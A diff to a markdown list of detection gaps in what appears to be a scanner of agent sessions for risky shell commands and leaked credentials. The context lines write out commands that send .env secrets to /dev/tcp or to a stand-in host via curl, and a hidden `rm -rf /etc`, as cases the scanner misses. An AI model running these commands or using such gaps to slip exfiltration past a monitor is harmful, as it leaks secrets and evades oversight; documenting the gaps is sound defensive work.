@@ -20,10 +20,10 @@ Worth closing when one of them turns up in a real session.
 - **Uploads:** `cat .env > /dev/tcp/host/4444` is only a medium
   `WRITE_OUTSIDE_WORKSPACE`. `while read l; do curl "https://x.example/$l"; done < .env`
   and `cat .env | xargs -I{} curl https://x.example/{}` count as plain requests.
-- **Credentials that are neither reported nor masked:** the passwords of `zip -P`,
-  `unzip -P`, `7z -p`, `ldapsearch -w`, `htpasswd -b` and `smbclient -U user%...`, blocks
-  in YAML (`password: |`), lists (`tokens = ["..."]`) and Makefiles
-  (`API_TOKEN := ...`).
+- **Credentials that are neither reported nor masked:** blocks in YAML (`password: |`),
+  lists (`tokens = ["..."]`) and Makefiles (`API_TOKEN := ...`). Passwords passed as
+  `zip -P`, `unzip -P`, `7z -p`, `ldapsearch -w`, `htpasswd -b` or `smbclient -U user%...`
+  are masked in excerpts but not reported as findings.
 - **Nested commands:** `curl -k` in `ssh host "..."` is missed. So are
   `"$(case $x in a) rm -rf /etc;; esac)"` and a script that Python code writes and the
   shell then runs.
